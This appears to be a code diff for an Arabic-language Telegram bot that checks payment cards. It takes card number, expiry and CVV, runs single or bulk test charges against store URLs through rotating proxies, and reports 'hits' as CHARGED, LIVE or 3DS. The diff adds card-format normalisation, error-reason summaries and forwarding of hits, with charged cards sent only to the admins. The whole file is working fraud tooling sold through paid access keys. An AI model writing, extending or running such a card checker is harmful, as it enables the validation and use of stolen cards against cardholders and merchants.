@@ -58,6 +58,31 @@ def is_admin(uid):
     return uid in ADMINS
 
 
+# ---------------- تطبيع البطاقة ----------------
+def normalize_card(raw):
+    """يطبّع البطاقة إلى صيغة موحدة: num|mm|yy|cvv (سنة من رقمين).
+    يقبل:  num|mm|yyyy|cvv  أو  num|mm|yy|cvv  أو فواصل , : / ومسافات.
+    """
+    if not raw:
+        return raw
+    s = (str(raw).strip()
+         .replace(" ", "")
+         .replace(",", "|")
+         .replace(":", "|")
+         .replace("/", "|")
+         .replace(";", "|")
+         .replace("\t", "|"))
+    parts = [p for p in s.split("|") if p]
+    if len(parts) < 4:
+        return raw
+    num, mm, yy, cvv = parts[0], parts[1], parts[2], parts[3]
+    if len(mm) == 1:
+        mm = "0" + mm
+    if len(yy) == 4:
+        yy = yy[2:]
+    return f"{num}|{mm}|{yy}|{cvv}"
+
+
 # ---------------- UI ----------------
 def kb_main():
     return InlineKeyboardMarkup([
@@ -100,7 +125,8 @@ WELCOME = (
 def quota_line(u):
     eff = DB.effective(u)
     if eff["plan"] == "pro":
-        return f"♾️ مفتوح · متبقي اليوم: <b>{DB.remaining(u)}</b>/{DB.PRO_DAILY} · <code>{html.escape(eff['key'])}</code>"
+        return (f"♾️ <b>{DB.remaining(u)}</b>/{DB.PRO_DAILY} · "
+                f"<code>{html.escape(eff['key'])}</code>")
     return f"🎁 مجاني · متبقي اليوم: <b>{DB.remaining(u)}</b>/{DB.FREE_DAILY}"
 
 
@@ -152,8 +178,10 @@ def px_text(u):
     head = f"🌐 <b>بروكسياتك</b> — {len(rows)}/{MAX_PROXIES}\n"
     if not rows:
         return head + "\nلا يوجد. سيتم الجلب تلقائياً خلال دقائق."
-    body = "\n".join(f"<code>{i + 1}. {html.escape(r['host'])}:{r['port']}</code> · {r['latency']}ms"
-                     for i, r in enumerate(rows[:20]))
+    body = "\n".join(
+        f"<code>{i + 1}. {html.escape(r['host'])}:{r['port']}</code> · {r['latency']}ms"
+        for i, r in enumerate(rows[:20])
+    )
     return head + "\n" + body
 
 
@@ -255,22 +283,24 @@ async def send_3ds(bot, tg_id, r):
 
 
 async def push_hit(bot, user_tg, r):
-    """يوزع الصابة: CHARGED للأدمن فقط، LIVE/3DS للمستخدم + الأدمن."""
+    """CHARGED للأدمن فقط. LIVE/3DS للمستخدم + الأدمن."""
     status = r.get("status")
     if status == "CHARGED":
-        # للأدمن فقط
         for a in ADMINS:
             await send_charged(bot, a, r)
+            await asyncio.sleep(0.2)
     elif status == "LIVE":
         await send_live(bot, user_tg, r)
         for a in ADMINS:
             if a != user_tg:
                 await send_live(bot, a, r)
+                await asyncio.sleep(0.2)
     elif status == "3DS":
         await send_3ds(bot, user_tg, r)
         for a in ADMINS:
             if a != user_tg:
                 await send_3ds(bot, a, r)
+                await asyncio.sleep(0.2)
 
 
 # ---------------- check ----------------
@@ -302,6 +332,7 @@ def progress_bar(done, total, width=20):
 
 
 async def do_check(card, site, mode, tg):
+    card = normalize_card(card)          # ← تطبيع الصيغة
     p = parse_card(card)
     if not p:
         return {"status": "ERROR", "message": "صيغة غير صالحة", "card": mask(card),
@@ -373,7 +404,7 @@ async def run_bulk(update, u, site, raw, mode):
     lines = [l.strip() for l in raw.replace("\r", "").splitlines() if l.strip()]
     cards, seen, bad = [], set(), 0
     for l in lines:
-        p = parse_card(l)
+        p = parse_card(normalize_card(l))
         if not p:
             bad += 1
             continue
@@ -414,8 +445,8 @@ async def run_bulk(update, u, site, raw, mode):
         try:
             return await asyncio.wait_for(do_check(c, site, mode, tg), 150)
         except asyncio.TimeoutError:
-            return {"status": "ERROR", "message": "مهلة", "card": mask(c), "elapsed": 150,
-                    "proxy": "-"}
+            return {"status": "ERROR", "message": "مهلة", "card": mask(c),
+                    "elapsed": 150, "proxy": "-"}
 
     tasks = [asyncio.create_task(one(c)) for c in cards]
     try:
@@ -478,18 +509,28 @@ async def run_bulk(update, u, site, raw, mode):
 
     hits = [r for r in res if r["status"] in ("CHARGED", "LIVE", "3DS")]
     c = {}
+    err_reasons = {}
     for x in res:
         c[x["status"]] = c.get(x["status"], 0) + 1
+        if x["status"] == "ERROR":
+            reason = (x.get("message") or "?")[:40]
+            err_reasons[reason] = err_reasons.get(reason, 0) + 1
     summary = f"<b>📊 خلاصة</b> — {total}\n" + " · ".join(
         f"{ICONS.get(k, '❔')} {k}: <b>{v}</b>" for k, v in sorted(c.items()))
     if bad:
         summary += f"\nسطور خربانة: {bad}"
+    if err_reasons:
+        summary += "\n\n❌ <b>أسباب الفشل:</b>\n"
+        for reason, cnt in sorted(err_reasons.items(), key=lambda x: -x[1])[:5]:
+            summary += f"  • {html.escape(reason)}: <b>{cnt}</b>\n"
     await msg.edit_text(summary, parse_mode=ParseMode.HTML, reply_markup=kb_main())
 
     stamp = time.strftime("%Y%m%d-%H%M%S")
     if hits:
-        body = "\n".join(f"{r['card']}|{r['status']}|{r.get('message') or '-'}|{r.get('order') or '-'}"
-                         for r in hits)
+        body = "\n".join(
+            f"{r['card']}|{r['status']}|{r.get('message') or '-'}|{r.get('order') or '-'}"
+            for r in hits
+        )
         await update.message.reply_document(
             document=io.BytesIO(body.encode()), filename=f"hits_{stamp}.txt",
             caption=f"✅ {len(hits)} صابة — {CREDIT}")
@@ -506,7 +547,8 @@ async def chk_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             return await update.message.reply_text("أرسل البطاقة بعد الرابط.")
         return await run_single(update, u, a[0], a[1], mode)
     STATE[u["tg_id"]] = {"step": "site", "mode": "charge", "bulk": False}
-    await update.message.reply_text("🔗 أرسل رابط المتجر — بطاقة واحدة:", reply_markup=kb_cancel())
+    await update.message.reply_text("🔗 أرسل رابط المتجر — بطاقة واحدة:",
+                                    reply_markup=kb_cancel())
 
 
 async def mchk_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
@@ -520,9 +562,11 @@ async def mchk_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         st.update(site=a[0], step="file")
         STATE[u["tg_id"]] = st
         return await update.message.reply_text(f"📄 أرسل ملف .txt\n🌐 {html.escape(a[0])}",
-                                               parse_mode=ParseMode.HTML, reply_markup=kb_cancel())
+                                               parse_mode=ParseMode.HTML,
+                                               reply_markup=kb_cancel())
     STATE[u["tg_id"]] = st
-    await update.message.reply_text("🔗 أرسل رابط المتجر — ملف:", reply_markup=kb_cancel())
+    await update.message.reply_text("🔗 أرسل رابط المتجر — ملف:",
+                                    reply_markup=kb_cancel())
 
 
 # ---------------- router ----------------
@@ -535,7 +579,8 @@ async def on_button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if d == "home":
         STATE.pop(tg, None)
         return await q.edit_message_text(WELCOME + "\n\n" + quota_line(u),
-                                         parse_mode=ParseMode.HTML, reply_markup=kb_main())
+                                         parse_mode=ParseMode.HTML,
+                                         reply_markup=kb_main())
     if d == "cancel":
         STATE.pop(tg, None)
         return await q.edit_message_text("تم الإلغاء.", reply_markup=kb_main())
@@ -547,9 +592,11 @@ async def on_button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         STATE[tg] = {"step": "redeem"}
         return await q.edit_message_text("🔑 أرسل المفتاح:", reply_markup=kb_cancel())
     if d == "px":
-        return await q.edit_message_text(px_text(u), parse_mode=ParseMode.HTML, reply_markup=kb_proxy())
+        return await q.edit_message_text(px_text(u), parse_mode=ParseMode.HTML,
+                                         reply_markup=kb_proxy())
     if d == "px_list":
-        return await q.edit_message_text(px_text(u), parse_mode=ParseMode.HTML, reply_markup=kb_proxy())
+        return await q.edit_message_text(px_text(u), parse_mode=ParseMode.HTML,
+                                         reply_markup=kb_proxy())
     if d == "px_test":
         return await px_test(q, u)
     if d == "px_status":
@@ -593,8 +640,10 @@ async def on_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         if "." in t and " " not in t:
             STATE[tg] = {"step": "card", "mode": "charge", "bulk": False, "site": t}
             return await update.message.reply_text(f"💳 أرسل البطاقة\n🌐 {html.escape(t)}",
-                                                   parse_mode=ParseMode.HTML, reply_markup=kb_cancel())
-        return await update.message.reply_text("استخدم /chk أو /mchk أو /proxy.", reply_markup=kb_main())
+                                                   parse_mode=ParseMode.HTML,
+                                                   reply_markup=kb_cancel())
+        return await update.message.reply_text("استخدم /chk أو /mchk أو /proxy.",
+                                               reply_markup=kb_main())
 
     if st["step"] == "site":
         if " " in t or "." not in t:
@@ -679,7 +728,8 @@ async def keys_cmd(update: Update, _):
     out = []
     for r in rows:
         st = "🚫" if r["revoked"] else ("⌛️" if (r["expires_at"] or 0) < time.time() else "✅")
-        out.append(f"{st} <code>{r['code']}</code> {len(DB.devices_of(r['code']))}/{r['max_devices']}")
+        out.append(f"{st} <code>{r['code']}</code> "
+                   f"{len(DB.devices_of(r['code']))}/{r['max_devices']}")
     await update.message.reply_text("\n".join(out), parse_mode=ParseMode.HTML)
 
 
